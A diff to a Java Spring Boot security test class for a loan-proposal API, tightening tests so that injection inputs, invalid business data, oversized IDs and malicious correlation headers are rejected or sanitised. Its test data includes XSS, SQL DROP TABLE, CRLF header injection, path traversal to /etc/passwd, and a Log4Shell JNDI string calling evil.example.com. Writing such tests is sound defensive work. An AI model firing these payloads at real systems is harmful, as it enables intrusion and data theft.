@@ -12,8 +12,8 @@ import org.junit.jupiter.params.ParameterizedTest;
 import org.junit.jupiter.params.provider.ValueSource;
 import org.mockito.ArgumentCaptor;
 import org.springframework.beans.factory.annotation.Autowired;
-import org.springframework.boot.webmvc.test.autoconfigure.AutoConfigureMockMvc;
 import org.springframework.boot.test.context.SpringBootTest;
+import org.springframework.boot.webmvc.test.autoconfigure.AutoConfigureMockMvc;
 import org.springframework.http.MediaType;
 import org.springframework.test.context.bean.override.mockito.MockitoBean;
 import org.springframework.test.web.servlet.MockMvc;
@@ -26,14 +26,16 @@ import java.util.Map;
 import static org.assertj.core.api.Assertions.assertThat;
 import static org.mockito.ArgumentMatchers.any;
 import static org.mockito.ArgumentMatchers.anyString;
+import static org.mockito.Mockito.lenient;
 import static org.mockito.Mockito.mock;
+import static org.mockito.Mockito.never;
 import static org.mockito.Mockito.verify;
-import static org.mockito.Mockito.when;
 import static org.springframework.test.web.servlet.request.MockMvcRequestBuilders.delete;
 import static org.springframework.test.web.servlet.request.MockMvcRequestBuilders.get;
 import static org.springframework.test.web.servlet.request.MockMvcRequestBuilders.patch;
 import static org.springframework.test.web.servlet.request.MockMvcRequestBuilders.post;
 import static org.springframework.test.web.servlet.request.MockMvcRequestBuilders.put;
+import static org.springframework.test.web.servlet.result.MockMvcResultMatchers.header;
 import static org.springframework.test.web.servlet.result.MockMvcResultMatchers.status;
 
 @SpringBootTest(properties = "camunda.client.enabled=false")
@@ -56,14 +58,14 @@ class PropostaSecurityTest {
         step3 = mock(PublishMessageCommandStep3.class);
         CamundaFuture<PublishMessageResponse> future = mock(CamundaFuture.class);
 
-        when(camundaClient.newPublishMessageCommand()).thenReturn(step1);
-        when(step1.messageName(anyString())).thenReturn(step2);
-        when(step2.correlationKey(anyString())).thenReturn(step3);
-        when(step3.messageId(any())).thenReturn(step3);
-        when(step3.timeToLive(any(Duration.class))).thenReturn(step3);
-        when(step3.variables(any(Map.class))).thenReturn(step3);
-        when(step3.send()).thenReturn(future);
-        when(future.join()).thenReturn(mock(PublishMessageResponse.class));
+        lenient().when(camundaClient.newPublishMessageCommand()).thenReturn(step1);
+        lenient().when(step1.messageName(anyString())).thenReturn(step2);
+        lenient().when(step2.correlationKey(anyString())).thenReturn(step3);
+        lenient().when(step3.messageId(any())).thenReturn(step3);
+        lenient().when(step3.timeToLive(any(Duration.class))).thenReturn(step3);
+        lenient().when(step3.variables(any(Map.class))).thenReturn(step3);
+        lenient().when(step3.send()).thenReturn(future);
+        lenient().when(future.join()).thenReturn(mock(PublishMessageResponse.class));
     }
 
     @ParameterizedTest
@@ -71,9 +73,10 @@ class PropostaSecurityTest {
             "<script>alert('xss')</script>",
             "'; DROP TABLE propostas; --",
             "id-1\r\nInjected-Header: evil",
-            "${jndi:ldap://evil.example.com/a}"
+            "${jndi:ldap://evil.example.com/a}",
+            "../../etc/passwd"
     })
-    void shouldTreatInjectionPayloadsAsPlainDataWithoutHtmlReflection(String maliciousInput) throws Exception {
+    void shouldRejectInjectionPayloadsWithBadRequest(String maliciousInput) throws Exception {
         String escaped = maliciousInput
                 .replace("\\", "\\\\")
                 .replace("\"", "\\\"")
@@ -88,19 +91,65 @@ class PropostaSecurityTest {
                 }
                 """.formatted(escaped);
 
+        mockMvc.perform(post("/propostas")
+                        .contentType(MediaType.APPLICATION_JSON)
+                        .content(payload))
+                .andExpect(status().isBadRequest());
+
+        verify(camundaClient, never()).newPublishMessageCommand();
+    }
+
+    @ParameterizedTest
+    @ValueSource(strings = {
+            "{\"propostaId\":\"PROP-1\",\"cpf\":\"123\",\"nomeCliente\":\"Maria\",\"rendaMensal\":5000}",
+            "{\"propostaId\":\"PROP-1\",\"cpf\":\"12345678901\",\"nomeCliente\":\"Maria\",\"rendaMensal\":-100}",
+            "{\"propostaId\":\"PROP-1\",\"cpf\":\"12345678901\",\"nomeCliente\":\"Maria\",\"rendaMensal\":0}",
+            "{\"propostaId\":\"PROP-1\",\"cpf\":\"12345678901\",\"nomeCliente\":\"Maria\",\"rendaMensal\":999999999999}",
+            "{\"propostaId\":\"PROP-1\",\"cpf\":\"12345678901\",\"nomeCliente\":\"<script>xss</script>\",\"rendaMensal\":5000}",
+            "{\"propostaId\":\"\",\"cpf\":\"12345678901\",\"nomeCliente\":\"Maria\",\"rendaMensal\":5000}"
+    })
+    void shouldRejectCorruptedOrOutOfBoundsBusinessData(String invalidPayload) throws Exception {
+        mockMvc.perform(post("/propostas")
+                        .contentType(MediaType.APPLICATION_JSON)
+                        .content(invalidPayload))
+                .andExpect(status().isBadRequest());
+
+        verify(camundaClient, never()).newPublishMessageCommand();
+    }
+
+    @Test
+    void shouldSanitizeMaliciousCorrelationIdHeaderAndSetSecurityHeaders() throws Exception {
+        String payload = """
+                {
+                  "propostaId": "prop-sec-hdr",
+                  "cpf": "12345678901",
+                  "nomeCliente": "Maria",
+                  "rendaMensal": 5000.00
+                }
+                """;
+
         MvcResult result = mockMvc.perform(post("/propostas")
+                        .header("X-Correlation-Id", "evil\r\nSet-Cookie: hacked=true")
                         .contentType(MediaType.APPLICATION_JSON)
                         .content(payload))
                 .andExpect(status().isAccepted())
+                .andExpect(header().string("X-Content-Type-Options", "nosniff"))
+                .andExpect(header().string("X-Frame-Options", "DENY"))
+                .andExpect(header().string("Referrer-Policy", "no-referrer"))
+                .andExpect(header().string("Cache-Control", "no-store"))
                 .andReturn();
 
-        assertThat(result.getResponse().getContentType()).startsWith("text/plain");
-        assertThat(result.getResponse().getContentAsString()).isEqualTo("Proposta enviada ao Zeebe: " + maliciousInput);
+        String returnedCorrelation = result.getResponse().getHeader("X-Correlation-Id");
+        assertThat(returnedCorrelation).doesNotContain("evil", "\r", "\n", "Set-Cookie");
+    }
 
-        @SuppressWarnings("unchecked")
-        ArgumentCaptor<Map<String, Object>> captor = ArgumentCaptor.forClass(Map.class);
-        verify(step3).variables(captor.capture());
-        assertThat(captor.getValue().get("propostaId")).isEqualTo(maliciousInput);
+    @Test
+    void shouldRejectFilterInjectionAndInvalidTaskKeys() throws Exception {
+        mockMvc.perform(get("/propostas/prop\"OR\"1=1/status")).andExpect(status().isBadRequest());
+        mockMvc.perform(get("/propostas/auditoria").param("propostaId", "'; DROP TABLE auditoria_eventos;--"))
+                .andExpect(status().isBadRequest());
+        mockMvc.perform(post("/propostas/tarefas/0/aprovar")).andExpect(status().isBadRequest());
+        mockMvc.perform(post("/propostas/tarefas/-5/negar")).andExpect(status().isBadRequest());
     }
 
     @Test
@@ -155,7 +204,7 @@ class PropostaSecurityTest {
     }
 
     @Test
-    void shouldHandleLargePayloadWithoutServerCrash() throws Exception {
+    void shouldRejectOversizedPropostaIdPayload() throws Exception {
         String largeId = "A".repeat(65_536);
         String payload = """
                 {
@@ -169,6 +218,6 @@ class PropostaSecurityTest {
         mockMvc.perform(post("/propostas")
                         .contentType(MediaType.APPLICATION_JSON)
                         .content(payload))
-                .andExpect(status().isAccepted());
+                .andExpect(status().isBadRequest());
     }
 }
